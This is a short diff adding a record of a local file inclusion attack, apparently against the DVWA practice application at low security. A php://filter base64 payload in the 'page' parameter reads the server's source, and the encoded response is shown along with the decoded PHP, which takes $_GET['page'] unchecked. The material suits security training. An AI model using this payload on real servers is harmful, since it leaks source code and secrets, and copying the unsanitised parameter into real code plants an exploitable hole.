@@ -1,0 +1,10 @@
+REQUEST:  GET /vulnerabilities/fi/?page=php://filter/convert.base64-encode/resource=source/low.php
+Cookie:   PHPSESSID=…; security=low
+
+RESPONSE (verbatim excerpt):
+PD9waHANCg0KLy8gVGhlIHBhZ2Ugd2Ugd2lzaCB0byBkaXNwbGF5DQokZmlsZSA9ICRfR0VUWyAncGFnZScgXTsNCg0KPz4NCg==
+# base64-decode ->
+<?php
+
+// The page we wish to display
+$file = $_GET[ 'page' ];
